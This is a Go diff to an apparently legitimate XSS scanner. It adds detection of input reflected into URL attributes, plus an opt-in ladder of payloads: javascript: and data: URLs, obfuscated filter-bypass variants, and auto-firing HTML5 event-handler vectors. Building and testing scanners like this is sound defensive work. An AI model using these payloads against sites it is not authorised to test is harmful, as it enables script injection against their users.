@@ -557,6 +557,16 @@ func probe(c *httpx.Client, in Input, token string, ep endpoint, u *ui.UI) ([]mo
 		}
 		entry.FindingID, entry.Severity = f.ID, f.Severity
 		findings = append(findings, f)
+	case "attribute-url":
+		f := manualURLFinding(base, reqURL, ua, ep.param, resp, token)
+		if lf, label, ok, tried := runLadder(c, in, ep, kind, token, false, &probes); ok {
+			f = lf
+			entry.Proof = "URL-attribute payload reflected: " + label
+		} else if tried > 0 {
+			f.Description += fmt.Sprintf(" %d URL-scheme payload(s) were filtered/encoded; manual bypass may still work.", tried)
+		}
+		entry.FindingID, entry.Severity = f.ID, f.Severity
+		findings = append(findings, f)
 	case "script", "style":
 		f := manualFinding(base, reqURL, ua, ep.param, kind, resp, token)
 		if lf, label, ok, tried := runLadder(c, in, ep, kind, token, false, &probes); ok {
@@ -599,12 +609,43 @@ func classify(body []byte, idx int) string {
 	lt := strings.LastIndex(s, "<")
 	gt := strings.LastIndex(s, ">")
 	if lt > gt {
-		if strings.LastIndex(s, "\"") > lt || strings.LastIndex(s, "'") > lt {
+		dq := strings.LastIndex(s, "\"")
+		sq := strings.LastIndex(s, "'")
+		q := dq
+		if sq > q {
+			q = sq
+		}
+		if q > lt {
+			if urlAttribute(s[lt:q]) {
+				return "attribute-url"
+			}
 			return "attribute"
+		}
+		if urlAttribute(s[lt:idx]) {
+			return "attribute-url"
 		}
 		return "unquoted"
 	}
 	return "text"
+}
+
+// urlAttrRe captures the attribute name in a tag fragment ending at '='.
+var urlAttrRe = regexp.MustCompile(`(?i)([a-z0-9:_-]+)\s*=\s*$`)
+
+// urlAttribute reports whether the tag fragment ends in a navigable URL
+// attribute (href/src/action/…), where a javascript: or data: value executes
+// when the element is activated.
+func urlAttribute(tagFragment string) bool {
+	m := urlAttrRe.FindStringSubmatch(tagFragment)
+	if len(m) < 2 {
+		return false
+	}
+	switch strings.ToLower(m[1]) {
+	case "href", "src", "action", "formaction", "data", "poster", "background",
+		"dynsrc", "cite", "xlink:href", "codebase":
+		return true
+	}
+	return false
 }
 
 // crossHostRedirect reports the host of a redirect that leaves scope — almost
@@ -719,6 +760,27 @@ func xssFinding(base, reqURL, ua, param, kind string, resp *httpx.Response, toke
 		Description: "The parameter is reflected into HTML without encoding; the inert proof string (" + kind +
 			" context) survived verbatim. Manual PoC (not sent by ARAH): replace the proof value with a context-specific " +
 			`payload such as "'><svg onload=alert(document.domain)> and verify in a browser. ` + cspNote(resp),
+		Source: "arah",
+	}
+}
+
+// manualURLFinding covers reflections inside a navigable URL attribute. The
+// inert proof is not executable there, so this starts as a low manual-review
+// finding; the opt-in ladder can upgrade it with a javascript:/data: payload.
+func manualURLFinding(base, reqURL, ua, param string, resp *httpx.Response, token string) model.Finding {
+	return model.Finding{
+		ID:       "reflection-url-attribute-" + slug(param),
+		Title:    "Reflected input in a URL attribute — javascript:/data: review (CWE-79)",
+		Severity: model.SevLow,
+		Category: "xss",
+		Target:   base,
+		URL:      reqURL,
+		Evidence: fmt.Sprintf("Request: GET %s\nResponse: HTTP %d · %s\nContext: URL attribute (href/src/action/…)\nProof: %s\nCSP: %s\n\n...%s...",
+			reqURL, resp.Status, resp.Header.Get("Content-Type"), "inert proof survived verbatim", cspOrNone(resp), windowAround(resp.Body, token, 160)+"\n\n"+cspNote(resp)),
+		Repro: fmt.Sprintf("curl -sS -A '%s' '%s' | grep -F '%s'", ua, reqURL, token),
+		Description: "The value is reflected inside a navigable URL attribute (href, src, action, formaction, …). " +
+			"An inert proof does not execute there; a javascript: or data: value executes when a user activates the element " +
+			"(click/navigation), so this needs manual or ladder confirmation (`-payloads basic|advanced`).",
 		Source: "arah",
 	}
 }
@@ -912,6 +974,11 @@ func contextPayloads(kind, token, level string) []candidate {
 				rawCand(`<svg onload=`+call+`>`),
 				plainCand(`<body onscroll=`+call+`><br><input autofocus>`),
 				plainCand(`"><svg onload=`+call+`>"@x.y`),
+				// Auto-firing HTML5 vectors (no hover/click required).
+				plainCand(`<input autofocus onfocus=`+call+`>`),
+				plainCand(`<video><source onerror=`+call+`>`),
+				plainCand(`<marquee onstart=`+call+`>`),
+				plainCand(`<svg><animate onbegin=`+call+`>`),
 			)
 		}
 		return p
@@ -928,6 +995,20 @@ func contextPayloads(kind, token, level string) []candidate {
 				plainCand(`" onmouseover=`+call+` "`),
 				entityCand(`&quot;><svg onload=`+call+`>`),
 				plainCand(`" autofocus onfocus=alert&#40;'`+token+`'&#41; x="`),
+			)
+		}
+		return p
+	case "attribute-url":
+		p := []candidate{
+			plainCand(`javascript:` + call),
+			plainCand(`data:text/html,<script>` + call + `</script>`),
+			plainCand(`javascript:` + call + `//`),
+		}
+		if level == "advanced" {
+			p = append(p,
+				plainCand("java\tscript:"+call),
+				plainCand(`&#106;avascript:`+call),
+				plainCand(`java`+"\n"+`script:`+call),
 			)
 		}
 		return p
